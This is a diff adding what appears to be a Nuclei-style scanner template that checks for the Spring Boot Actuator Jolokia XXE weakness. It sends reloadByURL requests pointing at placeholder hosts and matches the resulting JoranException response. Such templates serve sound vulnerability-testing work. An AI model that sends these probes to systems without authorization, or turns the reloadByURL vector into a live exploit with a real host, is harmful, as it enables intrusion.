@@ -1,0 +1,26 @@
+id: springboot-actuators-jolokia-xxe
+info:
+  name: Spring Boot Actuators (Jolokia) XXE
+  severity: high
+  tags:
+  - springboot
+  - jolokia
+  - xxe
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/jolokia/exec/ch.qos.logback.classic:Name=default,Type=ch.qos.logback.classic.jmx.JMXConfigurator/reloadByURL/http:!/!/nonexistent:31337!/logback.xml'
+  - '{{BaseURL}}/actuator/jolokia/exec/ch.qos.logback.classic:Name=default,Type=ch.qos.logback.classic.jmx.JMXConfigurator/reloadByURL/http:!/!/random:915!/logback.xml'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - http:\/\/nonexistent:31337\/logback.xml
+    - reloadByURL
+    - JoranException
+  - type: status
+    status:
+    - 200
